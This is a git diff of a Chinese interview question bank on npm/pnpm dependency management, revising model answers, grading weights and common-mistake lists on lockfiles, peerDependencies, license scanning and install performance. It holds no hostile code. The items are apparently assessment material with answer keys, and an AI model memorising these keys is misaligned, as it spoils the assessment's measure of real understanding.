+- 节奏与分级：patch 级可自动合并（CI 全绿前提下），minor 人工 review，major 强制人工 + 迁移评估；带安装脚本或高风险标记的包自动指派安全团队。
+- 冲突处理：开启自动 rebase（lockfile 冲突由 Renovate 重新生成而不是手工修）；长期未合并的 PR 自动关闭，防止陈旧分支持续冲突。
 
-- **自定义规则**：
-  - 禁止自动升级 major 版本，除非人工审批。
-  - 对带 postinstall 脚本或高风险包设置自动 assign 给安全团队。
+### 纪律
 
-- **冲突处理**：
-  - 配置 Renovate 自动 rebase 冲突的 PR。
-  - 对长期未合并的升级 PR 做过期关闭，避免 lockfile 持续冲突。
+- lockfile 变更必须与触发它的 package.json 变更同 PR，禁止单独手改提交。
+- 本地统一用 `packageManager` 字段声明的包管理器版本（Corepack 强制），避免不同成员生成不同格式的 lockfile。
+- 定期 `pnpm dedupe`/`npm dedupe` 收敛重复版本，保持 lockfile 可读、缓存高效。
 
-### 最佳实践
-
-- lockfile 变更必须和源码变更在同一 PR 中，不能单独手动改 lockfile。
-- 禁止在本地用 `npm install` 更新 lockfile 后直接提交，应使用一致的包管理器命令。
-- 定期运行 `pnpm dedupe` / `npm dedupe` 清理 lockfile 中重复版本。
-- 对 lockfile 做 `.gitattributes` 配置，减少 review 噪音。
 
 **评分维度**：
 - 能说明 CI 中严格安装与缓存策略（30%）
@@ -5000,10 +5041,12 @@ lockfile 不仅是安装快照，也是 CI 缓存、Docker 构建层缓存、自
 - 能给出 lockfile 治理最佳实践（20%）
 
 **常见错误**：
-- CI 中使用 `npm install` 而非 `npm ci`，导致 lockfile 被意外修改。
-- Docker 中先 COPY 全部源码再 install，无法利用缓存。
-- Renovate 未分组，导致大量 PR 和 lockfile 冲突。
-- 手动编辑 lockfile 解决冲突，引入安全风险。
+
+- CI 用 `npm install` 代替 `npm ci`：lockfile 在流水线里被悄悄改写，"本地好好的"与"线上装的树不同"同时成立。
+- Dockerfile 先 `COPY . .` 再 install：每改一行源码依赖层缓存全部失效，镜像构建慢一倍还找不出原因。
+- Renovate 不分组、不限频：升级 PR 洪水互相制造 lockfile 冲突，团队干脆批量关闭，安全补丁也被一起忽略。
+- lockfile 冲突靠手工编辑解决：integrity 被改错、版本被指错都没有机器校验，必须用包管理器重新生成并跑全量测试。
+
 
 **延伸追问**：
 - 如果 Renovate PR 导致 lockfile 冲突，如何设计自动化的 rebase 策略？
@@ -5063,51 +5106,44 @@ lockfile 不仅是安装快照，也是 CI 缓存、Docker 构建层缓存、自
 
 **参考答案**：
 
-### 为什么会出现两个 webpack 版本
+### 1. 为什么会出现两个 webpack 版本
 
-在 npm 6 中：
+先把机制讲准确：npm 6 的 hoisting 会尽量把满足所有约束的单一版本提升到顶层。本题中 `app` 要 `webpack@^5.70.0`，`my-loader` 要 `webpack@^5.0.0`——两个范围**重叠**，正常解析会只装一份最新的 5.x（如 5.90），同时满足两者，**并不会**出现两份 webpack。
 
-- `app` 声明 `webpack@^5.70.0`，安装到顶层 node_modules。
-- `my-loader` 把 `webpack` 放在 `dependencies` 中，npm 会为其单独安装一份兼容版本。
-- 如果 `my-loader` 内部安装的 `webpack@^5.0.0` 解析到与顶层不同的版本（如 5.0.0 vs 5.70.0），就会出现两个 webpack。
-- webpack 这种构建工具通常不应被多个实例同时加载，会导致 loader 上下文不一致、plugin 行为异常。
+真正出现两份的典型情况是范围**不重叠**：
 
-### 正确的插件声明
+- loader 把范围写死或过窄（如 `"webpack": "~5.0.0"`，只允许 5.0.x），顶层装 5.70 满足不了它，npm 6 会把 5.0.x 嵌套装进 `my-loader/node_modules/webpack`；
+- 或者宿主停在 webpack 4，而 loader 声明 `^5.0.0`——一份 4.x 在顶层，一份 5.x 嵌套在 loader 下。
 
-webpack loader 应该将 webpack 声明为 **peerDependency**，而不是 dependency：
+题目给定条件下若确实观察到两份，说明 loader 实际解析到了与顶层不兼容的版本。无论哪种情况，根因相同：**构建工具本体被当成了普通传递依赖**。两个 webpack 实例并存会导致 loader 上下文、`compiler`/`compilation` 对象跨实例传递时行为异常（`instanceof` 判断失败、插件系统紊乱、缓存失效）。
 
-~~~json
+### 2. 正确的插件 package.json
+
+```json
 {
   "name": "my-loader",
   "peerDependencies": {
     "webpack": "^5.0.0"
   },
   "devDependencies": {
-    "webpack": "^5.0.0"
+    "webpack": "^5.70.0"
   }
 }
-~~~
+```
 
-- `peerDependencies`：表示“我作为插件需要宿主提供 webpack”。
-- `devDependencies`：本地开发测试用。
+- `peerDependencies`：声明"我由宿主提供 webpack 并与之共享"，loader 上下文永远来自宿主那一份。
+- `devDependencies`：本地开发与测试自用，不随发布传递。
 
-### npm 6 与 npm 7+ 的差异
+### 3. npm 6 与 npm 7+ 的行为差异
 
-- **npm 6**：peerDependencies 不会自动安装，缺失时只报警告。如果宿主没装 webpack，插件会找不到 webpack。
-- **npm 7+**：默认会自动安装 peerDependencies，如果版本冲突会安装失败。因此如果 `my-loader` 把 webpack 放 dependencies，npm 7 更可能直接报错。
-- 无论哪个版本，插件都不应该把 webpack 放进 `dependencies`。
+- npm 6：peerDependencies 只警告不安装，缺失时 loader 运行时报 `Cannot find module 'webpack'`。
+- npm 7+：默认自动安装 peerDependencies，且会主动检查冲突——宿主 webpack 版本不满足 peer 范围时直接 `ERESOLVE` 安装失败（可用 `--legacy-peer-deps` 回退旧行为）。也就是说 npm 7+ 把"声明错误"从运行时隐患提前成了安装期错误，这是好事。
 
-### 验证方法
+### 验证与预防
 
-- `npm ls webpack` 查看 webpack 版本树。
-- `npm why webpack`（npm 8+）查看引入路径。
-- 发布前用 `npm pack` 检查最终 package.json。
+- `npm ls webpack` 查看完整版本树；发布前 `npm pack` 检查 package.json 没有把 webpack 留在 dependencies。
+- loader 文档明确支持的 webpack 版本矩阵，CI 按矩阵跑测试。
 
-### 最佳实践
-
-- 插件/loader 的宿主依赖必须声明为 peerDependencies。
-- 在文档中明确支持的 webpack 版本范围。
-- CI 中跑 `npm ls` 检查没有重复的核心依赖。
 
 **评分维度**：
 - 能解释两个 webpack 版本出现的原因（30%）
@@ -5116,10 +5152,12 @@ webpack loader 应该将 webpack 声明为 **peerDependency**，而不是 depend
 - 能给出验证与最佳实践（15%）
 
 **常见错误**：
-- 把 webpack 等宿主依赖放进插件的 dependencies。
-- 认为 npm 7 自动安装 peerDependencies 后就可以乱用 dependencies。
-- 不验证 `npm ls`，导致运行时出现多版本 webpack。
-- 插件文档没有明确支持的 webpack 版本。
+
+- 认为"npm 会自动去重，webpack 放 dependencies 也没事"：只有版本范围重叠时才能去重，不重叠就静默装出两个实例。
+- 在 dependencies 与 peerDependencies 里同时声明 webpack：dependencies 优先生效，peer 语义作废。
+- 排查时只看顶层 `node_modules`，不跑 `npm ls webpack`：嵌套在 `my-loader/node_modules` 下的第二份实例完全看不见。
+- 以为 npm 7+ 自动装 peer 就一劳永逸：版本不兼容时安装直接 ERESOLVE 失败，团队用 `--legacy-peer-deps` 绕过反而掩盖声明错误。
+
 
 **延伸追问**：
 - 如果业务项目同时使用了两个 major 版本的 webpack，loader 插件该如何兼容？
@@ -5172,36 +5210,41 @@ const graph = {
 
 **参考答案**：
 
-### 实现
+### 实现（DFS + 回溯，防循环依赖）
 
-~~~js
+```js
 function findDependencyPaths(graph, targetName) {
-  const paths = [];
+  const results = [];
+  const stack = [];        // 当前路径（label 数组）
+  const onPath = new Set(); // 当前路径上的节点，防止循环依赖死循环
 
-  function dfs(node, currentPath) {
+  function dfs(node) {
     const label = `${node.name}@${node.version}`;
-    currentPath.push(label);
+    if (onPath.has(label)) return; // 循环依赖：沿该分支不再深入
+    onPath.add(label);
+    stack.push(label);
 
     if (node.name === targetName) {
-      paths.push([...currentPath]);
-    } else if (Array.isArray(node.dependencies)) {
-      for (const dep of node.dependencies) {
-        dfs(dep, currentPath);
-      }
+      results.push([...stack]); // 拷贝路径，避免被后续回溯污染
+    }
+    for (const dep of node.dependencies || []) {
+      dfs(dep);
     }
 
-    currentPath.pop();
+    stack.pop();
+    onPath.delete(label);
   }
 
-  dfs(graph, []);
-
-  // 过滤掉只包含根节点自身的情况（如果 targetName 等于根节点名）
-  return paths.filter(p => p.some(node => node.startsWith(`${targetName}@`)));
+  dfs(graph);
+  return results;
 }
+```
 
+运行题目给定数据：
+
+```js
 const graph = {
-  name: "app",
-  version: "1.0.0",
+  name: "app", version: "1.0.0",
   dependencies: [
     { name: "A", version: "1.0.0", dependencies: [
       { name: "lodash", version: "4.17.21", dependencies: [] }
@@ -5211,26 +5254,31 @@ const graph = {
     ]}
   ]
 };
-
 console.log(findDependencyPaths(graph, "lodash"));
-~~~
+// [
+//   ["app@1.0.0", "A@1.0.0", "lodash@4.17.21"],
+//   ["app@1.0.0", "B@1.0.0", "lodash@4.17.21"]
+// ]
+```
+
+### 关键实现点
+
+- 路径要拷贝：`results.push(stack)` 是引用，回溯后所有结果指向同一个被清空的数组，必须 `[...stack]`。
+- 回溯要对称：递归返回前 `stack.pop()` 并从 `onPath` 移除，否则兄弟分支的路径会互相污染。
+- `dependencies || []` 兜底：叶子节点可能没有该字段。
+- 循环依赖：用"当前路径集合"（而非全局 visited）判定——全局 visited 会漏掉"经不同路径到达同一节点"的合法结果。
 
 ### 复杂度
 
-- 时间复杂度：O(N)，N 为依赖树节点总数，每个节点访问一次。
-- 空间复杂度：O(H)，H 为树高度，用于递归栈和当前路径。
+- 时间 O(N)，N 为依赖树节点数（退化为链时递归深度即 N）。
+- 空间 O(H × L)，H 为树高（递归栈 + onPath），L 为结果路径数；结果集本身不算额外开销。
 
-### 扩展思路
+### 扩展方向
 
-- 处理循环依赖：用 Set 记录已访问节点名+版本，避免死循环。
-- 处理版本差异：按 `name@version` 去重，同一包不同版本视为不同节点。
-- 输出格式：可返回路径数组，也可返回依赖深度、重复次数等统计。
+- 统计目标包的引入次数、按直接依赖分组——`pnpm why` 的输出形态。
+- 真实 lockfile 场景：节点按 `name@version` 区分（同名不同版本是不同节点），并需处理 peerDependencies、workspace 链接与嵌套依赖图。
+- 树特别深时（数万节点）改显式栈迭代，避免调用栈溢出。
 
-### 与真实工具对比
-
-- `pnpm why <pkg>` 本质就是此类路径查找。
-- `npm ls` 通过解析 lockfile 实现类似功能。
-- 真实场景还需处理嵌套依赖图、peerDependencies、workspace 引用等复杂关系。
 
 **评分维度**：
 - 能写出正确的 DFS 递归或迭代实现（40%）
@@ -5239,10 +5287,12 @@ console.log(findDependencyPaths(graph, "lodash"));
 - 能提到循环依赖、版本去重等扩展（20%）
 
 **常见错误**：
-- 路径没有深拷贝，导致所有路径指向同一个数组引用。
-- 没有回溯 currentPath，导致路径累积错误。
-- 没有处理 node.dependencies 缺失的情况。
-- 递归过深时栈溢出，未考虑用迭代或限制深度。
+
+- `results.push(currentPath)` 不做拷贝：所有结果引用同一数组，回溯结束后全部变成空数组或最后一条路径的重复。
+- 漏写回溯 `pop()`：路径里混入兄弟分支节点，输出类似 `app → A → lodash → B → lodash` 的假路径。
+- 用全局 visited Set 防循环：会把"经 A 和经 B 到达 lodash"的第二条合法路径误杀。
+- `for...of node.dependencies` 不兜底 undefined：遇到叶子节点直接 TypeError。
+
 
 **延伸追问**：
 - 如果依赖图存在循环依赖，如何修改函数避免死循环？
@@ -5274,51 +5324,41 @@ console.log(findDependencyPaths(graph, "lodash"));
 
 **参考答案**：
 
-### 扫描原理
+### 扫描流程
 
-1. **读取 lockfile / 依赖树**：
-   - 工具首先解析 `package-lock.json`、`yarn.lock`、`pnpm-lock.yaml` 或直接遍历 `node_modules`。
-   - 构建完整的依赖图，包含直接依赖和间接依赖。
+1. 构建依赖清单：
+   - `license-checker`：遍历 node_modules，逐包读取 package.json（因此必须先完成安装）。
+   - `pnpm licenses list`：直接解析 `pnpm-lock.yaml`，不读 node_modules，速度快一个量级。
+   - trivy/syft/cdxgen：以 lockfile、文件系统或容器镜像为输入，可同时产出 SBOM。
+2. 提取许可证：优先读 `license` 字段（应为 SPDX 表达式）；兼容老格式 `licenses` 数组；字段缺失或写 `SEE LICENSE IN ...` 时，回退读取包根目录的 LICENSE/COPYING 文件全文，用文本相似度算法归类到最接近的 SPDX ID；仍无法判定的标 UNKNOWN。
+3. 标准化：非标准写法（`Apache 2.0`、`MIT License`、`(MIT OR Apache-2.0)`）统一解析为 SPDX 表达式，双许可证按 OR/AND 语义建模。
 
-2. **提取许可证信息**：
-   - 读取每个包的 `package.json` 中的 `license` 或 `licenses` 字段。
-   - 如果字段缺失，读取包根目录的 LICENSE、COPYING、NOTICE 文件。
-   - 使用 SPDX 解析器将文本识别为标准化许可证标识（如 MIT、Apache-2.0）。
+### 冲突识别逻辑
 
-3. **标准化与分类**：
-   - 将 `license: "SEE LICENSE IN LICENSE.txt"` 这类非标准值标记为未知。
-   - 处理复合许可证（如 `"(MIT OR Apache-2.0)"`），按 SPDX 表达式解析。
+工具本身不做法律判断，而是把标准化结果与企业策略比对：
 
-### 识别许可证冲突
+- 允许清单：MIT、ISC、BSD-2/3-Clause、Apache-2.0（注意 Apache-2.0 与 GPL-2.0 不兼容，组合使用需评估）。
+- 禁止清单：GPL-3.0、AGPL-3.0、SSPL、UNKNOWN——对"以 SaaS/分发形态交付"的前端产物通常直接阻断。
+- 条件清单：LGPL/MPL-2.0，需确认使用方式（动态链接/仅构建期使用/是否修改源码）后人工放行。
+- 双许可证：`(MIT OR GPL-3.0)` 取允许分支并记录选择，而不是按包含 GPL 拦截。
 
-工具通过与企业策略比对来判断冲突：
+冲突高发区在**传递依赖**：直接依赖全是 MIT，第三层依赖里藏一个 GPL，必须全树扫描才能发现。
 
-- **允许清单**：MIT、Apache-2.0、BSD-2-Clause、BSD-3-Clause 等。
-- **禁止清单**：GPL-3.0、AGPL-3.0、自定义闭源、未知许可证。
-- **条件清单**：LGPL、MPL 等需要根据使用方式进一步评估。
-
-冲突类型包括：
-
-- 直接依赖使用了禁止类许可证。
-- 间接依赖（transitive dependency）触发了 copyleft 条款。
-- 复合许可证中所有分支都被禁止。
-- 许可证声明缺失，无法判定合规性。
-
-### 不同工具差异
+### 工具对比
 
 | 工具 | 数据源 | 特点 |
 |------|--------|------|
-| license-checker | node_modules | 老牌，依赖安装后扫描 |
-| pnpm licenses list | pnpm-lock.yaml | 不依赖 node_modules，速度快 |
-| trivy | lockfile / 镜像 | 同时做 CVE 和许可证扫描 |
-| fossa-cli | 多语言 | 企业级，支持策略配置和报告 |
+| license-checker | node_modules | 老牌简单，慢，需先安装 |
+| pnpm licenses list | pnpm-lock.yaml | 快，无需安装，信息粒度较粗 |
+| trivy | lockfile/镜像 | 许可证 + CVE 一体 |
+| fossa / snyk | 多语言 + 云服务 | 策略管理、审批流、报告完善 |
 
-### 最佳实践
+### 落地要点
 
-- 在 CI 中集成许可证扫描，禁止类许可证阻断构建。
-- 对未知许可证建立人工审批流程。
-- 发布内部包时强制填写标准 SPDX 许可证字段。
-- 将扫描结果导出为 SBOM 附件，便于审计。
+- CI 门禁：禁止清单命中即失败；UNKNOWN 进人工审批队列。
+- 内部包：强制写标准 SPDX 字段；标 `"UNLICENSED"` 的私有包走白名单豁免而非误杀。
+- 扫描结果导出 SPDX/CycloneDX 随产物归档，供法务与客户审计。
+
 
 **评分维度**：
 - 能说明扫描工具读取 lockfile/package.json/LICENSE 的流程（30%）
@@ -5327,10 +5367,12 @@ console.log(findDependencyPaths(graph, "lodash"));
 - 能对比不同工具并给出最佳实践（20%）
 
 **常见错误**：
-- 只扫描直接依赖，忽略间接依赖。
-- 不处理 SPDX 复合表达式，导致误报或漏报。
-- 认为 MIT/Apache 就一定安全，忽视专利、商标等其他法律问题。
-- 扫描工具只在本地运行，没有集成 CI 门禁。
+
+- 以为扫描就是读 `license` 字段：遇到 `licenses` 数组、缺失字段或 `SEE LICENSE IN ...` 就整批误判 UNKNOWN，必须做 LICENSE 文件全文识别兜底。
+- 只扫直接依赖：copyleft 问题最爱藏在第三、四层传递依赖里。
+- 用字符串相等比对许可证：`Apache 2.0`（非 SPDX 写法）、`MIT OR Apache-2.0`（缺括号）直接漏判，必须上 SPDX 表达式解析。
+- 把 `(MIT OR Apache-2.0)` 按"含 Apache"或"未知"误杀：OR 是二选一，应取企业允许的分支并记录，而不是拦截。
+
 
 **延伸追问**：
 - 如果某个依赖的 license 字段是 `"UNLICENSED"`，但实际仓库是 MIT，应如何处理？
@@ -5362,49 +5404,33 @@ console.log(findDependencyPaths(graph, "lodash"));
 
 **参考答案**：
 
-### 问题定位
+方法论是先测量再优化：把 install 拆解成解析、下载、链接、脚本四个阶段，数据指向哪里就治哪里，不要凭感觉调参数。
 
-- 使用 `pnpm install --reporter=append-only` 查看各阶段耗时。
-- 使用 `pnpm why <pkg>` 检查是否存在版本冲突导致的解析膨胀。
-- 分析 `pnpm-lock.yaml` 行数变化，判断是否有 peer dependency hell。
-- 检查网络：是否直连 npmjs、是否命中企业代理缓存。
+### 定位
 
-### 优化方案
+- `pnpm install --reporter=ndjson` 落日志，统计各阶段耗时占比：解析慢查依赖图，下载慢查网络，脚本慢查 postinstall。
+- `pnpm why <核心包>` + 统计 `pnpm-lock.yaml` 中同名包的版本数：判断是否存在版本碎片与 peer 组合膨胀（`.pnpm` 下大量 `pkg@ver(peerX@a)(peerY@b)` 变体）。
+- 对比 CI 与本地耗时：CI 慢得多通常是 store 缓存没配好；本地慢通常是首次解析或磁盘 I/O。
 
-1. **缓存优化**：
-   - 开启并共享 pnpm store（`~/.local/share/pnpm/store`）。
-   - CI 中缓存 store 目录，键值为 lockfile hash。
-   - 使用企业私有 registry 代理，减少外网下载。
+### 优化手段
 
-2. **解析优化**：
-   - 统一公共依赖版本，使用 `pnpm.catalogs` 或 `pnpm.overrides`。
-   - 解决 peerDependencies 冲突，减少虚拟包数量。
-   - 定期运行 `pnpm dedupe` 清理 lockfile。
+1. 缓存层：
+   - 本地与 CI 共用 pnpm 全局 store 的缓存策略；CI 以 lockfile 哈希为 key 缓存 store 目录（不要缓存整个 node_modules，链接结构不可靠）。
+   - 全部流量走企业代理 registry， tarball 就近命中。
+2. 解析层：
+   - 统一公共依赖版本：Monorepo 用 catalogs，跨包冲突用 `pnpm.overrides` 收敛；开启 `dedupe-peer-dependents` 合并 peer 组合。
+   - 定期 `pnpm dedupe`，把可合并的版本收拢，lockfile 变小解析自然快。
+3. 范围层：
+   - CI 只装需要的子集：`pnpm --filter @scope/app... install`（含依赖闭包）。
+   - 生产构建 `pnpm install --prod`，跳过整个 devDependencies 子树。
+4. 脚本层：CI 默认 `--ignore-scripts`，`onlyBuiltDependencies` 白名单放行原生模块——一个 node-gyp 编译就能吃掉几分钟。
+5. 环境层：全团队统一 pnpm 版本（`packageManager` 字段 + Corepack），避免不同版本反复重写 lockfile 格式触发全量重解析。
 
-3. **安装范围优化**：
-   - CI 生产构建使用 `pnpm install --prod` 跳过 devDependencies。
-   - 只对变更子包安装：`pnpm --filter @scope/pkg install`。
+### 度量与运营
 
-4. **网络与并发**：
-   - 配置 registry 镜像或企业代理。
-   - 调整 `network-concurrency` 和 `fetch-retries`。
+- 建立安装耗时基线：总时长、解析/下载/脚本分项、store 命中率进 CI 看板，超阈值告警。
+- 依赖总数、单包版本数、lockfile 行数纳入月度体检；很少变更且独立的子包可评估拆仓，缩小解析域。
 
-5. **生命周期脚本**：
-   - CI 默认 `--ignore-scripts`，避免 postinstall 执行耗时/风险。
-   - 对原生模块使用 `onlyBuiltDependencies` 精确控制。
-
-### 监控指标
-
-- 安装总时长、解析时长、下载时长、脚本执行时长。
-- store 缓存命中率。
-- lockfile 行数和不同版本数量。
-
-### 最佳实践
-
-- 本地和 CI 使用相同 pnpm 版本，避免 lockfile 格式冲突。
-- 将安装时间纳入 CI 基线，超过阈值自动告警。
-- 避免在 dependencies 中引入体积巨大的 dev-only 工具。
-- 对不常变动的子包，考虑拆分为独立仓库或发布为 npm 包。
 
 **评分维度**：
 - 能使用工具和指标定位安装慢的原因（20%）
@@ -5413,10 +5439,12 @@ console.log(findDependencyPaths(graph, "lodash"));
 - 能给出监控指标和最佳实践（10%）
 
 **常见错误**：
-- 每次都全量安装，不做缓存。
-- 允许版本冲突和 peer dependency hell 持续膨胀。
-- CI 中不忽略 postinstall 脚本，既慢又有安全风险。
-- 不监控安装时间，问题拖到无法忍受才处理。
+
+- 不看阶段数据就调 `network-concurrency`：大头往往在 peer 组合膨胀和 postinstall 脚本，网络参数调了也没用。
+- CI 缓存整个 node_modules 而不是 pnpm store：node_modules 里是符号链接，跨机器恢复即坏，还白白浪费缓存上传时间。
+- 本地开发也照抄 CI 的 `--frozen-lockfile`：改了 package.json 后装不上还抱怨工具难用——frozen 是 CI 语义，本地应正常解析。
+- 优化完一次就收工，不装基线监控：两个季度后 peer 组合再次膨胀，安装时间悄悄回到 10 分钟。
+
 
 **延伸追问**：
 - `pnpm dedupe` 与 `pnpm install --resolution-only` 有什么区别？
@@ -5448,52 +5476,35 @@ console.log(findDependencyPaths(graph, "lodash"));
 
 **参考答案**：
 
-### 体积膨胀原因
+### 膨胀的四个来源
 
-1. **重复安装**：
-   - 每个项目独立一份 node_modules，相同依赖重复存储。
-   - 同一依赖的不同版本各自保存完整副本。
+1. 重复存储：传统方案每个项目一份 node_modules，100 个项目装同一个 React 就是 100 份拷贝；同一包多个版本再各自存一份完整副本。
+2. 传递依赖爆炸：一个看似无害的直接依赖拉来几十上百个间接依赖（脚手架类项目轻松破千包）。
+3. 包内冗余文件：未配 `files`/`.npmignore` 的包把测试、文档、源码、sourcemap、示例全量发布；平均每个包的有效代码只占体积一部分。
+4. 平台二进制：esbuild、sharp、esbuild-sass 这类包为多平台预编译二进制，全量安装时白白下载用不到的架构。
 
-2. **间接依赖爆炸**：
-   - 一个直接依赖可能引入几十上百个间接依赖。
-   - 依赖树深度大，每个节点都有独立的 package.json、README、测试文件等。
+### 包管理器层面的优化机制
 
-3. **冗余文件**：
-   - 包作者未清理测试、文档、源码 map、TypeScript 声明等。
-   - `.npmignore` 或 `files` 字段配置不当。
+| 方案 | 机制 | 磁盘效果 |
+|------|------|---------|
+| npm（v5+） | 扁平化 hoist + lockfile，兼容版本提升到顶层复用 | 一般，跨项目零复用 |
+| yarn Classic | 同 npm，另有全局下载缓存（仍要解压复制） | 略好 |
+| yarn Berry PnP | 依赖以 zip 存全局缓存，`.pnp.cjs` 映射，不产生 node_modules 副本 | 很好 |
+| pnpm | 全局 content-addressable store + hard link，文件级复用 | 最优 |
 
-4. **原生二进制**：
-   - 某些包为不同平台下载多个二进制（如 esbuild、sharp）。
+### pnpm 的原理（重点）
 
-### 包管理器层面优化
+- 全局 store 按**文件内容哈希**存储：任何项目、任何版本里内容相同的文件物理上只存一份。
+- 安装是建链接不是复制：项目 `node_modules/.pnpm` 下的文件是指向 store 的 hard link（共享 inode，不占额外空间）；顶层 node_modules 是符号链接。跨项目、跨版本的复用都靠这一条。
+- 严格依赖树只装声明的依赖，从入口上减少冗余。
+- 配套维护命令：`pnpm store prune` 清理无引用文件，`pnpm dedupe` 收敛重复版本。
 
-| 管理器 | 优化机制 | 效果 |
-|--------|---------|------|
-| npm | 局部扁平化、lockfile、v9 后改进 dedupe | 一般 |
-| yarn Classic | 全局缓存、扁平化 | 较好 |
-| yarn Berry PnP | 全局 zip 缓存、无 node_modules 复制 | 很好 |
-| pnpm | 全局 content-addressable store + hard link | 最优 |
+### 其他补充手段
 
-### pnpm 优化原理
+- 发布侧：内部包配好 `files` 白名单，别把测试和文档发给全公司。
+- 依赖侧：`depcheck` 清未使用依赖；对多平台二进制包用 `optionalDependencies` 分平台声明或装后裁剪。
+- 镜像侧：Docker 多阶段构建，生产阶段只 COPY `--prod` 安装结果，node_modules 不进最终镜像层。
 
-- **全局 store**：所有项目的相同 tarball 只存一份。
-- **hard link**：同一文件在多个项目间共享物理存储，不复制。
-- **严格依赖树**：只安装声明的依赖，减少不必要的冗余。
-- **虚拟 store**：`.pnpm/{name}@{version}/node_modules/{name}` 中通过链接组织依赖关系。
-
-### 其他优化手段
-
-- **dedupe**：`npm dedupe`、`pnpm dedupe` 减少重复版本。
-- **清理**：`pnpm store prune` 删除未引用的 store 文件。
-- **package.json 瘦身**：使用 `files` 字段控制发布内容。
-- **依赖精简**：定期用 depcheck 清理未使用依赖。
-
-### 最佳实践
-
-- 大型 Monorepo 优先使用 pnpm。
-- 统一核心依赖版本，避免同一库多版本共存。
-- 发布内部包时精简产物，避免打包测试和源码。
-- CI 中定期清理和监控 node_modules 体积。
 
 **评分维度**：
 - 能分析重复安装、间接依赖、冗余文件、原生二进制等膨胀原因（35%）
@@ -5502,10 +5513,12 @@ console.log(findDependencyPaths(graph, "lodash"));
 - 能给出 dedupe、清理、瘦身等实践建议（15%）
 
 **常见错误**：
-- 认为 node_modules 体积大只是因为依赖多，忽视重复和冗余文件。
-- 把 pnpm 的 hard link 当成软链接，没理解磁盘共享机制。
-- 手动删除 node_modules 中的文件来“优化”，破坏依赖完整性。
-- 不控制内部包的 files 字段，发布大量无用文件。
+
+- 把膨胀全归因于"依赖太多"：大头是跨项目重复副本、同包多版本和包内冗余文件，减依赖数量治不了本。
+- 混淆 hard link 与 symlink 的作用：pnpm 省磁盘靠 hard link 共享 inode，symlink 只负责组织依赖可见性。
+- 手动进 node_modules 删"看着没用"的文件：破坏依赖完整性；pnpm 下还会污染全局 store，殃及本机所有项目。
+- 只在本地治理体积，Docker 镜像里照样打进几个 GB 的 dev 依赖和缓存层，产物镜像臃肿依旧。
+
 
 **延伸追问**：
 - 为什么 yarn Berry PnP 能显著减少磁盘占用，但对部分工具链兼容性较差？
@@ -5537,75 +5550,45 @@ console.log(findDependencyPaths(graph, "lodash"));
 
 **参考答案**：
 
-### 平台定位
-
-统一企业内部依赖治理入口，实现：
-
-- 依赖引入审批
-- 安全/许可证/质量扫描
-- 版本统一与冲突检测
-- SBOM 与发布审计
+平台定位：企业内部依赖的"统一入口与单一事实源"——谁在用、用的什么版本、有没有风险、该不该升级，一屏看清；治理动作（审批、阻断、修复）能直达 CI 与仓库。
 
 ### 系统架构
 
-~~~
-前端门户（依赖搜索、审批、报表）
-    ↓
-API 服务（Node/Java/Go）
-    ↓
+```text
+门户（依赖搜索 / 审批工单 / 健康度看板）
+   │
+API 服务（项目注册、策略配置、报表）
+   │
 扫描引擎集群
-  ├── CVE 扫描（OSV/NVD/Snyk）
-  ├── 许可证扫描（SPDX 解析）
-  ├── 行为风险扫描（postinstall / 网络请求）
-  └── 重复依赖与版本冲突检测
-    ↓
-元数据与 SBOM 存储（PostgreSQL + S3）
-    ↓
-CI/CD 插件 / CLI（npm/pnpm/yarn 集成）
-~~~
+ ├── lockfile 解析适配层（npm / yarn / pnpm 三格式）
+ ├── CVE 扫描（OSV / NVD / 商业库）
+ ├── 许可证扫描（SPDX 解析 + 企业策略）
+ ├── 行为风险（安装脚本、网络/文件 API 静态特征）
+ └── 重复与碎片检测（同包多版本、peer 冲突）
+   │
+元数据 + SBOM 存储（PostgreSQL + 对象存储）
+   │
+集成层：CI 插件 / CLI / 私有 registry 联动 / IM 通知
+```
 
 ### 核心模块
 
-1. **依赖引入审批**：
-   - 开发者提交申请，填写用途、替代方案、许可证、维护状态。
-   - 安全/架构团队审批，高风险包需额外评估。
+1. 依赖接入：GitHub App/GitLab Webhook 自动发现仓库与 lockfile，支持三种 lockfile 格式归一成统一依赖图模型——适配层是做多管理器支持的关键抽象。
+2. 引入审批：新增依赖自动开工单（用途、体积、许可证、维护度、替代品）；低风险自动通过，高风险路由安全团队；审批结论回写策略库。
+3. 扫描与门禁：PR 阶段增量扫描（lockfile diff），结果评论到 PR；命中禁止许可证或未豁免 critical CVE 阻断合并；支持带过期时间的豁免单。
+4. 版本统一：维护企业推荐版本清单；检测各仓库核心依赖版本偏差，一键生成 `overrides`/`resolutions` 配置或 Renovate group 规则。
+5. 发布审计：每次发版生成 SBOM（CycloneDX），记录构建来源（CI run、commit、provenance），支持按产物版本反查完整依赖树。
 
-2. **扫描引擎**：
-   - 解析 lockfile（package-lock.json / yarn.lock / pnpm-lock.yaml）。
-   - 调用 OSV、Snyk、license-checker 等能力。
-   - 对 postinstall 脚本做静态分析，识别危险 API（fs、net、child_process）。
+### 落地节奏
 
-3. **版本统一**：
-   - 维护企业级“推荐版本清单”。
-   - 检测各仓库依赖版本偏差，推送统一升级建议。
-   - 支持通过 CLI 一键生成 `overrides` / `resolutions` 配置。
+- 一期：只读接入 + 扫描报表 + 漏洞看板，先让数据可见，不产生任何阻断。
+- 二期：新增依赖审批 + PR 门禁（先告警后阻断，给团队适应期）。
+- 三期：自动修复 PR、策略引擎、与私有 registry 准入联动，形成闭环。
 
-4. **发布审计**：
-   - 每次发布生成 SBOM，记录 provenance、签名、构建来源。
-   - 与制品库关联，支持按版本追溯依赖树。
+### 度量
 
-### CI/CD 集成
+依赖总数、直接/传递依赖比、重复版本数、超 SLA 漏洞数、审批覆盖率、SBOM 生成率、修复 MTTR、各团队健康度评分。
 
-- 提供 CLI：`company-dep scan`、`company-dep audit`、`company-dep sbom`。
-- GitHub/GitLab CI 插件：PR 阶段自动扫描并评论结果。
-- 与私有 registry 联动，未审批包禁止下载。
-
-### 多包管理器支持
-
-- 抽象 lockfile 解析器，分别实现 npm/yarn/pnpm 解析适配器。
-- 统一依赖图模型，扫描引擎基于模型运行，不依赖具体管理器。
-
-### 度量与治理
-
-- 依赖总数、重复版本数、CVE 数量、许可证违规数。
-- 各团队依赖健康度评分。
-- 漏洞修复平均时长（MTTR）。
-
-### 最佳实践
-
-- 平台初期从轻量扫描+审批开始，逐步叠加功能。
-- 扫描结果要可解释，减少误报，避免团队抵触。
-- 与现有工具链（ Renovate、私有 registry、CI）深度集成，降低迁移成本。
 
 **评分维度**：
 - 能画出平台整体架构（25%）
